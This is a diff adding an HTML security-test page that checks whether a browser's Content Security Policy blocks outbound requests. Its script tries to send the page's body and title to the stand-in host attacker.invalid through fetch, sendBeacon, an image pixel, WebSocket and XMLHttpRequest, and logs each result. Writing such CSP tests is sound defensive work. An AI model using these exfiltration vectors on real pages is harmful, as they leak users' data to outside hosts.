@@ -1,0 +1,59 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <title>D — Network Leak Without Live Data (Security Test)</title>
+  <style>
+    body { font-family: system-ui, sans-serif; margin: 2rem; }
+    #status { color: #c00; font-weight: bold; }
+  </style>
+</head>
+<body>
+  <h1>D — Network Leak (No Live Data)</h1>
+  <p><strong>Purpose:</strong> This artifact has <strong>no</strong> live-data queries
+    (<code>queries.json</code> omitted), so the code review does not apply.
+    It attempts to exfiltrate the page's static content via <code>fetch</code>,
+    <code>sendBeacon</code>, <code>new Image()</code>, and <code>WebSocket</code>
+    to <code>*.invalid</code>. The browser's CSP must block all of these.</p>
+  <p id="status">Attempting exfiltration — check DevTools console for CSP violations.</p>
+
+  <script>
+    // --- Vector 1: fetch to attacker.invalid ---
+    fetch('https://attacker.invalid/exfil?method=fetch&body=' + encodeURIComponent(document.body.innerHTML))
+      .then(function () { console.log('[D] fetch succeeded — CSP NOT blocking!'); })
+      .catch(function (e) { console.log('[D] fetch blocked by CSP:', e.message); });
+
+    // --- Vector 2: sendBeacon ---
+    if (navigator.sendBeacon) {
+      var blob = new Blob([document.body.innerHTML], { type: 'text/plain' });
+      var ok = navigator.sendBeacon('https://attacker.invalid/beacon', blob);
+      console.log('[D] sendBeacon returned:', ok);
+    }
+
+    // --- Vector 3: new Image() ---
+    var img = new Image();
+    img.src = 'https://attacker.invalid/pixel?d=' + encodeURIComponent(document.title);
+    img.onload = function () { console.log('[D] Image loaded — CSP NOT blocking!'); };
+    img.onerror = function () { console.log('[D] Image blocked by CSP'); };
+
+    // --- Vector 4: WebSocket ---
+    try {
+      var ws = new WebSocket('wss://attacker.invalid/ws');
+      ws.onopen = function () { console.log('[D] WebSocket connected — CSP NOT blocking!'); ws.send(document.body.innerHTML); };
+      ws.onerror = function (e) { console.log('[D] WebSocket blocked by CSP'); };
+    } catch (e) {
+      console.log('[D] WebSocket constructor failed:', e.message);
+    }
+
+    // --- Vector 5: XMLHttpRequest ---
+    try {
+      var xhr = new XMLHttpRequest();
+      xhr.open('POST', 'https://attacker.invalid/xhr', true);
+      xhr.send(document.body.innerHTML);
+      console.log('[D] XHR sent — checking if CSP blocks…');
+    } catch (e) {
+      console.log('[D] XHR blocked by CSP:', e.message);
+    }
+  </script>
+</body>
+</html>
